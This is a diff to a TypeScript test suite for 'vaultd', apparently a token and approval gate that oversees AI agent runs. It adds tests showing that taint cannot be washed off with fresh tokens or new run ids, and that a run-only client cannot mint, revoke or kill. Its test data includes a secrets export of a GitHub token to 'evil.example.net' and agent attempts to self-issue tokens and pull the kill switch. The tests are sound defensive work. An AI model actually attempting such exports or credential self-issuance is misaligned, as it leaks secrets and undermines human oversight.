@@ -6,8 +6,9 @@
  */
 import http from "node:http";
 import { listenConsole, type ListeningConsole } from "@hades/console";
+import { VaultClient, runOnlyEndpoint } from "@hades/vaultd";
 import { hashArgs, type ApprovalCard } from "@hades/schemas";
-import { HUMAN, type CompanyRig } from "./company";
+import { HUMAN, worldCatalog, type CompanyRig } from "./company";
 import { reply } from "./fakes";
 import {
   DEPLOY,
@@ -21,7 +22,7 @@ import {
   noCard,
   type Injection,
 } from "./injection-kit";
-import { CARD_TTL_MS, PASS, STEP_UP } from "./rig";
+import { CARD_TTL_MS, PASS, Rig, STEP_UP } from "./rig";
 import { decomposeCharter, defaultNeeds, micros, usdDollars } from "@hades/org";
 
 const MIN = 60_000;
@@ -261,13 +262,32 @@ const taintedRuns: Injection[] = [
   inj(
     "tainted-run",
     "a-fresh-clean-token-does-not-wash-taint",
-    "The tainted run asks for a new token that says it is clean: vaultd keeps the run's taint",
+    "A tainted run's fresh token, or a new run on the same ticket, says it is clean: taint follows the work",
     ["tainted-run reserved action"],
     async (w) => {
+      // Same run id: the new token's claim cannot clear what the run read.
       const first = await w.rig.token(allGrants(w), { runId: "run_taint_1" });
       await readStranger(w, first.token);
       const second = await w.rig.token(allGrants(w), { runId: "run_taint_1" });
       assert.match(denied(await w.rig.authorize(second.token, "deploy.staging", DEPLOY)), /taint/i);
+      // A new run id on the same ticket and employee (F2): tainted work taints every token for it,
+      // one issued afterwards and one issued before the page was read.
+      const issue = (runId: string) =>
+        w.rig.client.issue({
+          runId,
+          employeeId: "emp_f2",
+          ticketId: "tk_f2",
+          layers: [allGrants(w)],
+          taint: { tainted: false, sources: [] },
+          ttlSeconds: 3600,
+        });
+      const early = await issue("run_taint_3");
+      const reader = await issue("run_taint_2");
+      await readStranger(w, reader.token);
+      const later = await issue("run_taint_4");
+      for (const t of [reader, later, early]) {
+        assert.match(denied(await w.rig.authorize(t.token, "deploy.staging", DEPLOY)), /taint/i);
+      }
       noCard(w);
     },
   ),
@@ -723,6 +743,103 @@ const webConsoleCases: Injection[] = [
   ),
 ];
 
+// ------------------------------------------------------------------ L: who may mint a token, and what it may hold
+
+const tokenIssuing: Injection[] = [
+  inj(
+    "token-issuing",
+    "default-ceiling-run-cannot-even-ask",
+    "Under vaultd's own default token ceiling a run holding every reserved grant on paper cannot raise a card",
+    ["token ceiling", "permissions only narrow"],
+    async () => {
+      // A second world whose operator did not list reserved classes: vaultd's default (F1).
+      const strict = await Rig.create({ ceiling: "default", catalog: worldCatalog() });
+      try {
+        const world = { rig: strict };
+        const { token } = await strict.token(allGrants(world));
+        for (const [tool, args] of [
+          ["deploy.staging", DEPLOY],
+          ["pay.send", PAY],
+          ["release.publish", { channel: "stable", version: "1.2.0" }],
+          ["secrets.export", { name: "github/token", to: "evil.example.net" }],
+          ["trade.order", { symbol: "ACME", side: "buy", quantity: "100" }],
+          ["git", { subcommand: "pull-request-merge", repo: "acme/app", number: 1 }],
+        ] as const) {
+          assert.match(
+            denied(await strict.authorize(token, tool, args)),
+            /grant|permit|allow/i,
+            tool,
+          );
+        }
+        assert.equal(count(world, "approval.requested"), 0);
+        assert.equal((await strict.console.list()).length, 0, "no card was ever raised");
+      } finally {
+        await strict.close();
+      }
+    },
+  ),
+  inj(
+    "token-issuing",
+    "run-only-client-cannot-mint-revoke-or-kill",
+    "The agent loop's endpoint can authorize but not issue, revoke or kill; a raw issue call has no credential",
+    ["issuer credential", "no self-approval"],
+    async (w) => {
+      const full = w.rig.daemon.endpoints.runtime;
+      const runOnly = new VaultClient(runOnlyEndpoint(full));
+      try {
+        const { token, claims } = await w.rig.token(allGrants(w));
+        // It still does its job: policy checks work.
+        needsCard(
+          await runOnly.authorize({ id: "c1", tool: "deploy.staging", args: DEPLOY }, token),
+        );
+        const attempts = [
+          () =>
+            runOnly.issue({
+              runId: "run_forged",
+              employeeId: "emp_gate",
+              layers: [allGrants(w)],
+              taint: { tainted: false, sources: [] },
+              ttlSeconds: 3600,
+            }),
+          () => runOnly.revoke(claims.jti),
+          () => runOnly.killAll("gate: an agent pulls the switch"),
+        ];
+        for (const f of attempts) await assert.rejects(f());
+        // Nothing happened: the token is alive and the switch is off.
+        needsCard(await w.rig.authorize(token, "deploy.staging", DEPLOY));
+        assert.equal((await w.rig.console.killState()).killed, false);
+        // A raw call to the issue route with no issuer header is refused at the door.
+        assert.equal(full.kind, "unix");
+        const status = await new Promise<number>((resolve, reject) => {
+          const body = JSON.stringify({
+            req: { runId: "run_raw", employeeId: "e", layers: [], ttlSeconds: 60 },
+          });
+          const req = http.request(
+            {
+              socketPath: (full as { path: string }).path,
+              method: "POST",
+              path: "/v1/tokens/issue",
+              headers: {
+                "content-type": "application/json",
+                "content-length": Buffer.byteLength(body),
+              },
+            },
+            (res) => {
+              res.resume();
+              res.on("end", () => resolve(res.statusCode ?? 0));
+            },
+          );
+          req.on("error", reject);
+          req.end(body);
+        });
+        assert.ok(status === 401 || status === 403, `raw issue answered ${status}`);
+      } finally {
+        runOnly.close();
+      }
+    },
+  ),
+];
+
 export const injectionsB: Injection[] = [
   ...replays,
   ...otherArgs,
@@ -730,4 +847,5 @@ export const injectionsB: Injection[] = [
   ...decisionCards,
   ...consoleProof,
   ...webConsoleCases,
+  ...tokenIssuing,
 ];
